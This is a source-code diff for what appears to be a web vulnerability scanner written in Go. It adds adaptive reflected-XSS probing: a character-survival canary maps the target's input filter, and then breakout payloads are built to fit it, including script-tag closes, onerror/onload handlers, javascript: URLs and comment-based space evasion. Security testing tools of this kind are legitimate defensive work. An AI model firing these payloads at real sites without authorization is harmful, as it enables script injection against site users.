@@ -12,6 +12,7 @@ import (
 
 	"github.com/IloveSinigang666/roastmywebsite/internal/brain"
 	"github.com/IloveSinigang666/roastmywebsite/internal/core"
+	"github.com/IloveSinigang666/roastmywebsite/internal/detection"
 )
 
 // XSS probes discovered parameters for reflected cross-site scripting,
@@ -108,6 +109,71 @@ func priorFor(context string) float64 {
 	default:
 		return 0.8
 	}
+}
+
+// encToStringMap converts byte→string for JSON storage.
+func encToStringMap(m map[byte]string) map[string]string {
+	out := map[string]string{}
+	for c, enc := range m {
+		out[string(c)] = enc
+	}
+	return out
+}
+
+// adaptiveVariants constructs breakout candidates from the OBSERVED filter
+// profile instead of a fixed list — the mutation half of the adaptive
+// loop. Each variant uses only characters the server let through, in the
+// order a human would try them.
+func adaptiveVariants(ctx, survived, stripped, marker string) []string {
+	has := func(c byte) bool { return strings.IndexByte(survived, c) >= 0 }
+	var out []string
+	switch ctx {
+	case "script":
+		// script-string breakout needs < and / to close the block...
+		if has('<') && has('/') {
+			out = append(out, "</script><img src=x onerror="+marker+">")
+		}
+		// ...or any surviving quote to break out of the JS string
+		for _, q := range []string{"'", "\"", "`"} {
+			if has(q[0]) {
+				out = append(out, q+";"+marker+"//")
+			}
+		}
+	case "attribute":
+		if has('"') {
+			out = append(out, `"><img src=x onerror=`+marker+`>`)
+		}
+		if has('\'') {
+			out = append(out, `' onmouseover=`+marker+` x='`)
+		}
+		if has('`') {
+			out = append(out, "`><img src=x onerror="+marker+">`")
+		}
+		if !has(' ') && has('/') && has('<') {
+			// spaces stripped but markup survives: /**/ replaces them
+			out = append(out, `"><img/**/src=x/**/onerror=`+marker+`>`)
+		}
+	case "url":
+		if has(':') {
+			out = append(out, "javascript:"+marker+"//", "JaVaScRiPt:"+marker+"//")
+		}
+		if has('"') {
+			out = append(out, `"><img src=x onerror=`+marker+`>`)
+		}
+	default: // html
+		if has('<') {
+			if has('>') {
+				out = append(out, `<img src=x onerror=`+marker+`>`, `<svg onload=`+marker+`>`)
+			} else {
+				// > stripped: browsers still execute an unclosed tag
+				out = append(out, `<img src=x onerror=`+marker)
+			}
+		}
+		if has('/') && has('<') && !has(' ') {
+			out = append(out, `<svg/**/onload=`+marker+`>`)
+		}
+	}
+	return out
 }
 
 // evasionVariants are second-round shapes for filters that strip the plain
@@ -270,11 +336,49 @@ func xssProbe(ctx context.Context, mc *core.ModuleContext, p xssParam) error {
 		brain.Reason(mc, "suppressed", fmt.Sprintf("xss: %s %q — marker did not reflect unencoded anywhere (output-escaped), parameter is safe for reflection", p.u, p.name))
 		return nil
 	}
-	brain.Reason(mc, "hypothesis", fmt.Sprintf("xss: %s %q reflects into %s context — trying the context breakout then evasion variants", p.u, p.name, ctxName))
+
+	// 1b. Character survival diff: a marker-only probe (baseline region)
+	//     followed by the full canary alphabet — only what the canary
+	//     INTRODUCED counts, so the page's own markup never pollutes the
+	//     profile.
+	baseRegion, err := send(xssMarker)
+	if err != nil {
+		return nil
+	}
+	// the canary carries raw %/#/spaces: always-encode setter, never
+	// setParam's pre-encoded heuristic (POST forms encode correctly already)
+	var canaryResp *core.Probe
+	if p.post {
+		form := url.Values{}
+		for k, vs := range p.fields {
+			form[k] = vs
+		}
+		form.Set(p.name, detection.CharCanary+xssMarker)
+		canaryResp, err = mc.FetchScopedForm(ctx, p.u, form)
+	} else {
+		canaryResp, err = mc.FetchScoped(ctx, setParamAlways(mc.NextPathVariant(p.u), p.name, detection.CharCanary+xssMarker))
+	}
+	if err != nil {
+		return nil
+	}
+	survived, stripped, encoded := detection.CharSurvivalDiff(baseRegion.Body, canaryResp.Body, detection.CharCanary, xssMarker)
+	filterKnown := strings.Contains(canaryResp.Body, xssMarker)
+	fpKey := p.u + "|" + p.name
+	if mc.Shared != nil && mc.Shared.Brain() != nil {
+		mc.Shared.Brain().SetFilter(core.FilterProfile{
+			Key: fpKey, Survived: survived, Stripped: stripped,
+			Encoded: encToStringMap(encoded),
+		})
+	}
+	brain.Reason(mc, "belief", fmt.Sprintf("xss: %s %q character survival — raw: %q · stripped: %q · encoded: %d — payloads adapted to this filter", p.u, p.name, survived, stripped, len(encoded)))
+	brain.Reason(mc, "hypothesis", fmt.Sprintf("xss: %s %q reflects into %s context — variants constructed from the observed filter", p.u, p.name, ctxName))
 
 	// 2. Context breakout + evasion rounds until the canary reflects raw.
 	breakout := breakoutFor(ctxName)
-	variants := append([]string{breakout}, evasionVariants(ctxName)...)
+	variants := adaptiveVariants(ctxName, survived, stripped, xssMarker)
+	if len(variants) == 0 || !filterKnown {
+		variants = append([]string{breakout}, evasionVariants(ctxName)...)
+	}
 	for _, v := range variants {
 		if !mc.CanRequest(ctx) {
 			return nil
